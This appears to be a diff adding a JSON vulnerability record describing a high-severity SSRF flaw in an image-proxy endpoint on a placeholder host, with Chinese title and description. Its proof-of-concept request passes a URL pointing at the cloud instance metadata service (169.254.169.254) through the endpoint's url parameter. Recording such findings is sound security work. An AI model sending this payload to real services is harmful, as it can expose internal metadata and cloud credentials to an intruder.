@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0005",
+  "vuln_type": "ssrf",
+  "cwe": "CWE-918",
+  "title": "图片代理接口 SSRF",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "img.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://img.example.com/api/fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://img.example.com/"
+    },
+    "query": {"url": "http://169.254.169.254/latest/meta-data/"},
+    "client_ip": "198.51.100.66"
+  },
+  "description": "url 参数可访问内网元数据服务"
+}
